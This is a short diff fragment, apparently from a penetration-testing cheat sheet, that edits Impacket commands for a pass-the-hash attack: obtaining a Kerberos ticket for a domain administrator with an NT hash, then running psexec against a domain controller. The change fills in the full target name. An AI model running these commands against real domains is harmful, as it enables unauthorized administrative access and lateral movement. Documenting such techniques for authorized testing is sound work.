@@ -114,7 +114,7 @@ impacket-getTGT -hashes aad3b435b51404ee:<NT_HASH> corp.local/administrator
 export KRB5CCNAME=administrator.ccache
 
 # Use the ticket with psexec
-impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
+impacket-psexec -k -no-pass corp.local/administrator@dc01.corp.local
 ```
 
 Request a service ticket for a specific SPN:
